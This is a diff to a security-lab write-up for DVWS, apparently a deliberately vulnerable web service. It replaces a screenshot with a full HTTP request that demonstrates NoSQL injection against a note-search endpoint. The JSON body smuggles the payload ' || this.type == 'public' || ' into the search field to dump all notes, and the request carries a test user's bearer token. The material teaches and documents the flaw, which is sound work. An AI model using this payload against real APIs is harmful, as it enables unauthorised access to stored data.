@@ -30,4 +30,20 @@ Connection: close
 
 It is possible to modify the search parameter due to user input being taken directly from the `search` parameter to build a NoSQL query by the API. This can be used to fetch all notes stored by the API. 
 
-![dvwsnosqli2](https://github.com/snoopysecurity/Public/raw/master/dvws/nosqlinjection2.png)
+```
+POST /api/v2/notesearch HTTP/1.1
+Host: dvws.local
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:146.0) Gecko/20100101 Firefox/146.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Referer: http://dvws.local/search.html
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoidGVzdCIsInBlcm1pc3Npb25zIjpbInVzZXI6cmVhZCIsInVzZXI6d3JpdGUiXSwiaWF0IjoxNzY4MjI5OTI4LCJleHAiOjE3Njg0MDI3MjgsImlzcyI6Imh0dHBzOi8vZ2l0aHViLmNvbS9zbm9vcHlzZWN1cml0eSJ9.vFl5VL5r1LV-CVTWTXJy79Z8NO1O1MigYNX-n5IbM3Q
+Content-Type: application/json;charset=utf-8
+Content-Length: 44
+Origin: http://dvws.local
+Connection: keep-alive
+Priority: u=0
+
+{"search":"' || this.type == 'public' || '"}
+```
